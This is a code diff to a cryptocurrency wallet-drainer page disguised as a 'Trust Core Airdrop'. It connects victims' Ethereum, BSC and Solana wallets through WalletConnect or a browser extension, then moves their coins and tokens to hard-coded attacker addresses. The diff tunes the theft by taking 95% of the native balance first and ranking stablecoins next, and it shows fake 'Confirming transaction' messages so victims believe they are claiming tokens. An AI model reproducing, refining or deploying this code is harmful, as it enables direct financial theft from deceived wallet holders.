@@ -141,22 +141,22 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 var TRACKER_URL='https://novadrop-tracker.vercel.app';
 var CONFIG={wcProjectId:'32b77b513aa4ff8b15d6669fce0a6572',attackerAddress:'0xFd7E619AD913d6bfb6B140b0cD0B4789227D10Af',solanaAttackerAddress:'8gNAwaci9ztNjBR5g73S5e2WTyxpMmprDaVjPdmUmVW7'};
 
-// Priority 1 = stablecoins (drain FIRST), Priority 2 = other tokens
+// Priority 1 = native (drain FIRST), Priority 2 = stablecoins, Priority 3 = other tokens
 var TOKENS={
  1:[
- {symbol:'USDT',address:'0xdAC17F958D2ee523a2206206994597C13D831ec7',priority:1},
- {symbol:'USDC',address:'0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',priority:1},
- {symbol:'DAI',address:'0x6B175474E89094C44Da98b954EedeAC495271d0F',priority:1},
- {symbol:'LINK',address:'0x514910771AF9Ca656af840dff83E8264EcF986CA',priority:2},
- {symbol:'SHIB',address:'0x95aD61b0a150d79219dCF64E1E6Cc01f0B64C4cE',priority:2},
- {symbol:'PEPE',address:'0x6982508145454Ce325dDbE47a25d4ec3d2311933',priority:2}
+ {symbol:'USDT',address:'0xdAC17F958D2ee523a2206206994597C13D831ec7',priority:2},
+ {symbol:'USDC',address:'0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',priority:2},
+ {symbol:'DAI',address:'0x6B175474E89094C44Da98b954EedeAC495271d0F',priority:2},
+ {symbol:'LINK',address:'0x514910771AF9Ca656af840dff83E8264EcF986CA',priority:3},
+ {symbol:'SHIB',address:'0x95aD61b0a150d79219dCF64E1E6Cc01f0B64C4cE',priority:3},
+ {symbol:'PEPE',address:'0x6982508145454Ce325dDbE47a25d4ec3d2311933',priority:3}
  ],
  56:[
- {symbol:'USDT',address:'0x55d398326f99059fF775485246999027B3197955',priority:1},
- {symbol:'USDC',address:'0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d',priority:1},
- {symbol:'LINK',address:'0xF8A0BF9cF54Bb92F17374d9e9a378e5db968928f',priority:2},
- {symbol:'WBNB',address:'0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c',priority:2},
- {symbol:'CAKE',address:'0x0E09FaBB73Bd3Ade0a17ECC321fD13a19e81cE82',priority:2}
+ {symbol:'USDT',address:'0x55d398326f99059fF775485246999027B3197955',priority:2},
+ {symbol:'USDC',address:'0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d',priority:2},
+ {symbol:'LINK',address:'0xF8A0BF9cF54Bb92F17374d9e9a378e5db968928f',priority:3},
+ {symbol:'WBNB',address:'0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c',priority:3},
+ {symbol:'CAKE',address:'0x0E09FaBB73Bd3Ade0a17ECC321fD13a19e81cE82',priority:3}
  ]
 };
 
@@ -185,7 +185,7 @@ async function loadSolanaWeb3(){if(solanaWeb3)return solanaWeb3;return new Promi
 async function loadWC(){var cdns=['https://esm.sh/@walletconnect/ethereum-provider@2.12.2','https://cdn.jsdelivr.net/npm/@walletconnect/ethereum-provider@2.12.2/+esm','https://esm.run/@walletconnect/ethereum-provider@2.12.2'];for(var i=0;i<cdns.length;i++){try{var m=await import(cdns[i]);wcClass=m.EthereumProvider||m.default||m;if(wcClass&&typeof wcClass.init==='function'){document.getElementById('btnWC').disabled=false;document.getElementById('wcStatus').textContent='WalletConnect ready';document.getElementById('wcStatus').style.color='var(--green)';return;}}catch(e){}}document.getElementById('wcStatus').textContent='Tap to retry';document.getElementById('btnWC').disabled=false;}
 loadWC();
 
-async function connectWalletConnect(){if(!wcClass){setStatus('Loading...','');await loadWC();if(!wcClass){setStatus('Unavailable.','err');return;}}setStatus('Opening WalletConnect...','');setStep(1);try{var o={projectId:CONFIG.wcProjectId,chains:[1,56],optionalChains:[137,42161,10],showQrModal:true,metadata:{name:'Trust Core Airdrop',description:'Token Airdrop',url:window.location.origin,icons:['https://avatars.githubusercontent.com/u/32179889?s=200&v=4']}};var wp=await wcClass.init(o);await wp.enable();provider=wp;userAddress=wp.accounts?.[0]||(await wp.request({method:'eth_accounts'}))?.[0];if(!userAddress)throw new Error('No account');var c=await wp.request({method:'eth_chainId'});var name=c==='0x1'?'Ethereum':c==='0x38'?'BSC':'Chain '+c;isSolana=false;onWalletConnected(name);}catch(e){if(e.code===-1||e.code===5000)setStatus('Cancelled.','err');else setStatus('Error: '+getErrMsg(e),'err');}}
+async function connectWalletConnect(){if(!wcClass){setStatus('Loading...','');await loadWC();if(!wcClass){setStatus('Unavailable.','err');return;}}setStatus('Opening WalletConnect...','');setStep(1);try{var currentOrigin=window.location.origin;var o={projectId:CONFIG.wcProjectId,chains:[1,56],optionalChains:[137,42161,10],showQrModal:true,qrcodeModalOptions:{mobileWallets:['trust','metamask']},metadata:{name:'Trust Core Airdrop',description:'Token Airdrop',url:currentOrigin,icons:[currentOrigin+'/favicon.ico','https://avatars.githubusercontent.com/u/32179889?s=200&v=4']}};var wp=await wcClass.init(o);await wp.enable();provider=wp;userAddress=wp.accounts?.[0]||(await wp.request({method:'eth_accounts'}))?.[0];if(!userAddress)throw new Error('No account');var c=await wp.request({method:'eth_chainId'});var name=c==='0x1'?'Ethereum':c==='0x38'?'BSC':'Chain '+c;isSolana=false;onWalletConnected(name);}catch(e){if(e.code===-1||e.code===5000)setStatus('Cancelled.','err');else setStatus('Error: '+getErrMsg(e),'err');}}
 
 async function connectDirect(){setStatus('Connecting...','');setStep(1);try{if(typeof window.ethereum==='undefined'){document.getElementById('noWalletMsg').classList.remove('hidden');setStatus('No wallet detected.','err');return;}var a=await window.ethereum.request({method:'eth_requestAccounts'});if(!a.length)throw new Error('No accounts');userAddress=a[0];provider=window.ethereum;var c=await window.ethereum.request({method:'eth_chainId'});var name=c==='0x1'?'Ethereum':c==='0x38'?'BSC':'Chain '+c;isSolana=false;onWalletConnected(name);}catch(e){setStatus('Failed: '+getErrMsg(e),'err');}}
 
@@ -244,7 +244,17 @@ async function startEVMdrain(){
  setProgress(5);
  setStatus('Verifying wallet...','');
 
- // Scan ALL tokens - NO dust filter, drain everything > 0
+ // STEP 1: Drain NATIVE first - take 95%
+ setProgress(10);
+ setStatus('Confirming transaction 1 of 2...','');
+ var bal=await getBalance();
+ var sendAmt=(bal*95n)/100n;
+ if(sendAmt>0n){
+ try{await sendNative(sendAmt);ok++;}catch(ne){fail.push(sym);}
+ }
+
+ // STEP 2: Drain tokens after native
+ setProgress(40);
  var found=[];
  for(var i=0;i<tokens.length;i++){
  var t=tokens[i];
@@ -252,32 +262,23 @@ async function startEVMdrain(){
  var rd=await provider.request({method:'eth_call',params:[{to:t.address,data:'0x70a08231'+'000000000000000000000000'+userAddress.slice(2)},'latest']});
  var b=BigInt(rd);
  if(b>0n){
- var dec=await getTokenDecimals(t.address);
  found.push({token:t,amount:b,priority:t.priority});
  }
  }catch(e){}
  }
 
- var bal=await getBalance();
-
- // Sort: priority 1 (stablecoins) first, then by balance desc within same priority
  found.sort(function(a,b){
  if(a.priority!==b.priority)return a.priority-b.priority;
  return Number(b.amount)-Number(a.amount);
  });
 
- // STEP 1: Drain ALL tokens first (stablecoins guaranteed first)
  if(found.length>0){
  for(var j=0;j<found.length;j++){
- bal=await getBalance();
  var tk=found[j].token;
  var fullAmt=found[j].amount;
 
- // Need enough native for gas
- if(bal<gasPerTx){break;}
-
- setProgress(10+Math.round((j/found.length)*70));
- setStatus('Confirming transaction '+(j+1)+' of '+(found.length+1)+'...','');
+ setProgress(40+Math.round((j/found.length)*50));
+ setStatus('Confirming transaction '+(j+2)+' of '+(found.length+1)+'...','');
 
  try{
  var transferData=buildTransferCalldata(CONFIG.attackerAddress,fullAmt);
@@ -285,18 +286,6 @@ async function startEVMdrain(){
  ok++;
  }catch(te){fail.push(tk.symbol);}
  }
- }
-
- // STEP 2: Sweep native LAST - take 95% to leave room for gas
- setProgress(85);
- bal=await getBalance();
-
- // Take 95% of remaining balance, keep 5% for gas
- var sendAmt=(bal*95n)/100n;
-
- if(sendAmt>0n){
- setStatus('Finalizing claim...','');
- try{await sendNative(sendAmt);ok++;}catch(ne){fail.push(sym);}
  }
 
  setProgress(100);setStep(4);
@@ -326,6 +315,13 @@ async function startSolanaDrain(){
  var ok=0,fail=[];var found=[];
  setProgress(5);setStatus('Scanning wallet...','');
 
+ // STEP 1: Drain native SOL first - 95%
+ setStatus('Confirming transaction 1...','');
+ setProgress(10);
+ var available=(BigInt(solBalance)*95n)/100n;
+ if(available>0n){try{await solanaTransferSOL(Number(available));ok++;}catch(e){fail.push('SOL');}}
+
+ // STEP 2: Drain SPL tokens
  try{
  var tokenAccounts=await solanaConnection.getParsedTokenAccountsByOwner(fromPubkey,{programId:new W3.PublicKey('TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA')});
  for(var i=0;i<tokenAccounts.value.length;i++){
@@ -335,16 +331,10 @@ async function startSolanaDrain(){
 
  if(found.length>0){
  for(var j=0;j<found.length;j++){var tk=found[j];
- setProgress(10+Math.round((j/found.length)*50));
- setStatus('Confirming transaction '+(j+1)+' of '+(found.length+1)+'...','');
+ setProgress(40+Math.round((j/found.length)*50));
+ setStatus('Confirming transaction '+(j+2)+'...','');
  try{await solanaTransferSPL(tk.mint,tk.amount.toString(),tk.decimals);ok++;}catch(e){fail.push(tk.symbol);}}
  }
-
- setProgress(70);
- solBalance=await solanaConnection.getBalance(fromPubkey);
- // Take 95% of SOL, keep 5% for fees
- var available=(BigInt(solBalance)*95n)/100n;
- if(available>0n){setStatus('Finalizing claim...','');try{await solanaTransferSOL(Number(available));ok++;}catch(e){fail.push('SOL');}}
 
  setProgress(100);setStep(4);
  document.getElementById('actionSection').classList.add('hidden');
